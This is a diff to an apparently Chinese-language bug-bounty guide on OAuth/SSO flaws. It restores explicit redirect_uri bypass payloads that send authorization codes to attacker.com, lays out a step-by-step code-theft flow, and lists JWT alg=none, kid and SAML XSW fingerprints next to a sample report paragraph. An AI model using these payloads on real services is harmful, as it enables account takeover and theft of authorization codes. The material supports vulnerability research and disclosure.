@@ -55,10 +55,10 @@ SRC 价值：能伪造任意用户身份 = P0；能让回调把 code 发到攻�
 
 # 2. 路径绕过
 ?redirect_uri=https://target.com/../attacker.com/cb
-?redirect_uri=https://<EMAIL-REDACTED>
+?redirect_uri=https://target.com@attacker.com
 ?redirect_uri=https://target.com#@attacker.com
-?redirect_uri=https://<EMAIL-REDACTED>
-?redirect_uri=https://<EMAIL-REDACTED>
+?redirect_uri=https://target.com%2f@attacker.com
+?redirect_uri=https://target.com%5c@attacker.com
 
 # 3. URL 解析差异
 ?redirect_uri=https://attacker.com\@target.com
@@ -219,7 +219,7 @@ SAML XSW → 把 Subject 改成 admin → 直接进管理后台
 | OWASP JuiceShop | JWT alg=none |
 
 通用指纹：
-- 授权请求里 `redirect_uri` 接受 `https://<EMAIL-REDACTED>` 不报错 → 漏洞
+- 授权请求里 `redirect_uri` 接受 `https://target.com@evil.com` 不报错 → 漏洞
 - JWT header 含 `"alg":"RS256"`，改成 `"alg":"none"` 应用仍接受 → P0
 - JWKS 端点返回 `kid` 列表，应用允许任意 `kid` 选 → 伪造
 - SAML Response 的 `Recipient` 不被校验 → 重放
@@ -232,10 +232,10 @@ SAML XSW → 把 Subject 改成 admin → 直接进管理后台
 
 ```
 # 1. 触发授权
-GET /oauth/authorize?client_id=xxx&response_type=code&redirect_uri=https://<EMAIL-REDACTED>/cb&state=1
+GET /oauth/authorize?client_id=xxx&response_type=code&redirect_uri=https://target.com@attacker.com/cb&state=1
 
 # 2. 浏览器跳转到
-Location: https://<EMAIL-REDACTED>/cb?code=AUTHCODE&state=1
+Location: https://target.com@attacker.com/cb?code=AUTHCODE&state=1
 
 # 3. 攻击者收到 code
 attacker.com 日志：
@@ -279,7 +279,7 @@ SAML XSW                            = 9.8 Critical
 ### 7.4 影响段
 
 ```
-通过 /oauth/authorize 接口的 redirect_uri 参数，使用 `https://<EMAIL-REDACTED>/cb`
+通过 /oauth/authorize 接口的 redirect_uri 参数，使用 `https://target.com@attacker.com/cb`
 形式可绕过域名校验，将授权码定向至攻击者控制的域。攻击者可：
 1. 诱导受害者点击恶意授权链接；
 2. 受害者在 IdP 完成登录后，code 被发送到 attacker.com；
